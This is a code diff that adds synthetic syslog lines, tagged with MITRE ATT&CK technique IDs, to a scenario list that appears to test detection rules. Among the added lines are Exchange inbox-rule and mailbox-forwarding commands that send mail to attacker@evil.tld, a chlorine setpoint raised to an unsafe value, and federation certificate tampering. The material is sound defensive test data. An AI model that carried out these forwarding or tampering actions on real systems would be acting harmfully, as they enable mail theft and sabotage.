@@ -764,4 +764,21 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1200", desc: "BadUSB — HID descriptor from a mass-storage VID", line: "<13>Aug 19 14:14:00 WS01 EDR: HID keyboard descriptor enumerated from a mass-storage VID, BadUSB behaviour on port 3" },
   { technique: "T1562.001", desc: "Sysmon service stopped by an attacker", line: "<13>Aug 19 14:15:00 WS01 Service Control Manager: Sysmon service stopped by CORP\\attacker, EventID=7036" },
   { technique: "T1562.001", desc: "Splunk forwarder uninstalled outside maintenance", line: "<14>Aug 19 14:16:00 srv02 pkg: splunk forwarder uninstalled outside the maintenance window by root" },
+
+  // ── Batch: sliver-coverage rewrites (2.1057.0) ─────────────────────────────
+  { technique: "T1114.003", desc: "BEC — inbox rule forwarding externally and deleting", line: '<14>Aug 19 15:00:00 exo01 audit: New-InboxRule "Rule1" -ForwardTo attacker@evil.tld -DeleteMessage $true by jdoe@corp.com' },
+  { technique: "T1114.003", desc: "BEC — mailbox forwarding set without a copy retained", line: "<14>Aug 19 15:01:00 exo01 audit: Set-Mailbox jdoe -ForwardingSmtpAddress attacker@evil.tld -DeliverToMailboxAndForward $false" },
+  { technique: "T1071.004", desc: "DNS response policy zone rewrote a known-bad domain", line: "<14>Aug 19 15:02:00 dns01 named: RPZ rewrite for evil-c2.top, response policy zone match, client 10.0.0.5" },
+  { technique: "T1204.002", desc: "Attachment hash with a high VirusTotal detection count", line: "<14>Aug 19 15:03:00 mailgw01 scan: VirusTotal 54/72 detections for attachment hash 1a2b3c4d5e6f7890" },
+  { technique: "T1213.003", desc: "Bulk repository download by one token", line: "<14>Aug 19 15:04:00 github-audit: repo.download_zip 47 repositories by token ghp_REDACTED in 6 minutes" },
+  { technique: "T1484.002", desc: "Domain federation settings changed", line: "<14>Aug 19 15:05:00 exo01 audit: Set-MsolDomainFederationSettings executed for corp.com by attacker@corp.com" },
+  { technique: "T1484.002", desc: "AADInternals loaded on the AD FS server", line: "<13>Aug 19 15:06:00 adfs01 EDR: AADInternals module loaded, token-signing certificate replaced outside the rotation window" },
+  { technique: "T0836", desc: "Chlorine setpoint driven to an unsafe value", line: "<134>Aug 19 15:07:00 wtp-scada01 hmi: chlorine setpoint changed from 1.2 to 11.0 ppm by operator station 3" },
+  { technique: "T0822", desc: "Remote desktop tool session into a plant HMI", line: "<134>Aug 19 15:08:00 wtp01 net: TeamViewer session to the HMI from an external address 203.0.113.9" },
+  { technique: "T1190", desc: "CISA KEV entry unpatched past its due date", line: "<14>Aug 19 15:09:00 vuln01 tenable: CISA KEV entry CVE-2024-3400 present on host prod-web-01, unpatched past due date" },
+  { technique: "T1599", desc: "Double-tagged 802.1Q frame on an access port", line: "<134>Aug 19 15:10:00 sw01 %SW_MATM: double-tagged 802.1Q frame received on access port GigabitEthernet1/0/12" },
+  { technique: "T1599", desc: "DTP negotiation attempted on an access port", line: "<134>Aug 19 15:11:00 sw01 %DTP: negotiation attempt denied on access port GigabitEthernet1/0/9, switchport nonegotiate" },
+  { technique: "T1557", desc: "KNOB key-negotiation downgrade on Bluetooth", line: "<14>Aug 19 15:12:00 mtd01 agent: KNOB attack observed, key negotiation downgrade to 1 byte entropy on device SN-4412" },
+  { technique: "T1078", desc: "Revoked badge denied at a data-centre door", line: "<14>Aug 19 15:13:00 pacs01 lenel: badge 4120 denied at Data Center Door 2, credential revoked" },
+  { technique: "T1078", desc: "Tailgating detected at a cage entry", line: "<14>Aug 19 15:14:00 pacs01 lenel: tailgating detected at the cage entry, 2 persons 1 badge, anti-passback violation" },
 ];
